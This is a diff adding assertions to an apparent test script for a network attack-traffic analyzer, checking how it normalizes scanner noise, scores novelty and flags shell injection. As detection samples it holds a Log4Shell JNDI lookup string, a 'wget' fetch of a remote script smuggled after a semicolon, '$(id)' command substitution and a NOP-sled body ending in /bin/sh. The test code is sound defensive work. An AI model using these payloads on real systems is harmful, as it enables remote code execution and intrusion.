@@ -41,6 +41,27 @@ assert novelty("\x7fZQ\x01\x00\x00\x10AUTHBYPASS\x00\x90\x90\x90\x90\x90\x90\x90
 _, _, cl = score(known_t, known_f, [normalize(exploit), normalize(exploit.replace("id", "whoami")), "ZZZ unrelated qqq"],
                  [features(exploit, 80)] * 3)
 assert cl[0] == cl[1] != cl[2]
+# Scanner randomness must collapse to one template, or every probe is "novel" forever (real samples).
+def same(a, b):
+    assert normalize(a) == normalize(b), (normalize(a), normalize(b))
+same(req("/c/SXtZe9acT286rdDxJPSxa-zdX5ntBXCDwM6jXQ2kLSi1cuS_yeoyu-wfnfLp-OGJcYGNoILFdpflExwFpRN3EYWg"),
+     req("/c/-UlcWBj_iSPr5coJlqVHm73A5czU0VZYcjqji2V8zNqrXdYEXXVU8Wy9LlhYMIQ9WcrV6f8J42Auc_u8MyWehPNj32rfkp"))  # base64url
+same(req("/uaggz050mv"), req("/hsd7_hax22se9"))  # canary paths
+same(req("/", method="ZYQC"), req("/", method="DFQE"))
+tunnel = "CONNECT 51.222.140.50:7000 HTTP/1.1\r\nProxy-Connection: Keep-Alive\r\n\r\n\x00\x8d"
+same(tunnel + "".join(chr(random.randrange(256)) for _ in range(141)), tunnel + "".join(chr(random.randrange(256)) for _ in range(139)))
+# ...without flattening what an exploit is made of.
+assert "<RAND>" not in normalize(req("/x", body="A" * 300 + "\x90" * 64 + "/bin/sh", method="POST"))
+assert normalize(req("/owa/auth/logon.aspx")) != normalize(req("/global-protect/login.esp"))
+assert novelty(exploit) >= THRESHOLD and novelty(req("/", ua="${jndi:ldap://203.0.113.9/a}")) >= THRESHOLD
+# Only corroborated candidates alert; random bytes must not corroborate by matching a flag by chance.
+from analyzer import reasons
+assert reasons([], 1, 2) == [] and reasons(["shell"], 1, 1) == ["shell"]
+assert reasons([], 2, 3) == ["multi_sensor", "multi_source"]
+for _ in range(200):
+    assert not flags(tunnel + "".join(chr(random.randrange(256)) for _ in range(300)))
+assert flags(tunnel + "x; wget http://1.2.3.4/a.sh") == ["shell"]
+assert not flags("\x16\x03\x01$(9I\x06\x92") and not flags("\x0b${\xb9\x85\x00:") and flags("a=$(id)") == ["shell"]
 print("ok")
 from analyzer import KNOWN_SIG
 assert KNOWN_SIG.search("ET EXPLOIT Apache log4j RCE Attempt (http ldap) (CVE-2021-44228)")
